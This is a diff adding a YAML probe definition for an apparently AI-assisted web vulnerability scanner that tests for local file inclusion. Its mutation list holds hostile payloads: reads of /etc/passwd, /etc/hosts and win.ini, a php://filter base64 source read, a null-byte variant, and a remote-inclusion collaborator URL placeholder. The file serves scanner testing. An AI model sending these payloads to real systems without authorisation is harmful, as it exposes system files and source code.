@@ -1,0 +1,39 @@
+id: lfi_stream_wrapper
+name: Local File Inclusion & PHP Stream Wrappers
+category: FILE_INCLUSION
+description: Probes for runtime file execution/inclusion via direct absolute filesystem paths, base64 PHP stream wrappers, and null-bytes.
+wstg_id: WSTG-INPV-11
+portswigger_category: file-path-traversal
+severity: HIGH
+triggers:
+  param_names:
+    - file
+    - filename
+    - page
+    - include
+    - template
+    - view
+    - doc
+    - read
+    - load
+    - path
+    - source
+  param_locations:
+    - query
+    - form_body
+mutations:
+  - label: direct_posix_passwd
+    value: "/etc/passwd"
+  - label: direct_posix_hosts
+    value: "/etc/hosts"
+  - label: direct_win_ini
+    value: "C:\\windows\\win.ini"
+  - label: php_filter_base64
+    value: "php://filter/convert.base64-encode/resource=include.php"
+  - label: direct_posix_nullbyte
+    value: "/etc/passwd%00"
+  - label: collaborator_rfi
+    value: "<COLLABORATOR_URL>"
+rag_query: local file inclusion etc passwd php filter stream wrapper
+invariant_type: lfi_invariant
+repeater_tab_prefix: AI-FILE_INCLUSION
